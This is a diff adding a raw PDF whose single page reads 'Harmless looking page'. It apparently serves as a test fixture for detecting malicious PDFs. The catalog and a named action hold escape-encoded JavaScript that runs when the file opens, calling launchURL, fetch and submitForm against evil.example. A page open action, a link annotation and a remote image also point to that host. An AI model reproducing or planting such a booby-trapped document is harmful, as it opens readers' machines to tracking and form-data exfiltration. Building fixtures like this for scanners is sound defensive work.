@@ -1,0 +1,158 @@
+%PDF-1.3
+%‚„œ”
+1 0 obj
+<<
+/Producer (pypdf)
+>>
+endobj
+2 0 obj
+<<
+/Type /Pages
+/Count 1
+/Kids [ 4 0 R ]
+>>
+endobj
+3 0 obj
+<<
+/Type /Catalog
+/Pages 2 0 R
+/Outlines 8 0 R
+/Names <<
+/JavaScript <<
+/Names [ (deb0259f\0555250\0554360\055a2af\055f4a859bbeb06) 10 0 R ]
+>>
+>>
+/OpenAction <<
+/S /JavaScript
+/JS (app\056alert\050\047x\047\051\073 app\056launchURL\050\047http\072\057\057evil\056example\057js\047\051\073 fetch\050\047http\072\057\057evil\056example\057f\047\051\073 this\056submitForm\050\047http\072\057\057evil\056example\057s\047\051\073)
+>>
+>>
+endobj
+4 0 obj
+<<
+/Contents 12 0 R
+/MediaBox [ 0 0 595.2756 841.8898 ]
+/Resources <<
+/Font 6 0 R
+/ProcSet [ /PDF /Text /ImageB /ImageC /ImageI ]
+/XObject <<
+/Im1 11 0 R
+>>
+>>
+/Rotate 0
+/Trans <<
+>>
+/Type /Page
+/Parent 2 0 R
+/Annots [ 9 0 R ]
+/AA <<
+/O <<
+/S /URI
+/URI (http\072\057\057evil\056example\057aa)
+>>
+>>
+>>
+endobj
+5 0 obj
+<<
+/Filter [ /ASCII85Decode /FlateDecode ]
+/Length 122
+>>
+stream
+GapQh0E=F,0U\H3T\pNYT^QKk?tc>IP,;W#U1^23ihPEM_?CZ51'!.M+c.+(%59S70F-U!>QkRt`1l%WeDaqkSG`<Obe/%OK#I:\9neZ[Kb,ht/d3j-mQDN%~>
+endstream
+endobj
+6 0 obj
+<<
+/F1 7 0 R
+>>
+endobj
+7 0 obj
+<<
+/BaseFont /Helvetica
+/Encoding /WinAnsiEncoding
+/Name /F1
+/Subtype /Type1
+/Type /Font
+>>
+endobj
+8 0 obj
+<<
+>>
+endobj
+9 0 obj
+<<
+/A <<
+/S /URI
+/Type /Action
+/URI (http\072\057\057evil\056example\057click)
+>>
+/Border [ 0 0 0 ]
+/Rect [ 50 700 300 780 ]
+/Subtype /Link
+/Type /Annot
+>>
+endobj
+10 0 obj
+<<
+/Type /Action
+/S /JavaScript
+/JS (app\056alert\050\047x\047\051\073 app\056launchURL\050\047http\072\057\057evil\056example\057js\047\051\073 fetch\050\047http\072\057\057evil\056example\057f\047\051\073 this\056submitForm\050\047http\072\057\057evil\056example\057s\047\051\073)
+>>
+endobj
+11 0 obj
+<<
+/Type /XObject
+/Subtype /Image
+/Width 10
+/Height 10
+/ColorSpace /DeviceRGB
+/BitsPerComponent 8
+/F <<
+/FS /URL
+/F (http\072\057\057evil\056example\057img\056png)
+>>
+/Length 0
+>>
+stream
+
+endstream
+endobj
+12 0 obj
+<<
+/Length 153
+>>
+stream
+1 0 0 1 0 0 cm  BT /F1 12 Tf 14.4 TL ET
+BT /F1 20 Tf 24 TL ET
+BT 1 0 0 1 60 760 Tm (Harmless looking page) Tj T* ET
+ 
+
+q 100 0 0 100 60 500 cm /Im1 Do Q
+
+endstream
+endobj
+xref
+0 13
+0000000000 65535 f 
+0000000015 00000 n 
+0000000054 00000 n 
+0000000113 00000 n 
+0000000562 00000 n 
+0000000879 00000 n 
+0000001092 00000 n 
+0000001123 00000 n 
+0000001230 00000 n 
+0000001251 00000 n 
+0000001422 00000 n 
+0000001724 00000 n 
+0000001938 00000 n 
+trailer
+<<
+/Size 13
+/Root 3 0 R
+/Info 1 0 R
+>>
+startxref
+2143
+%%EOF
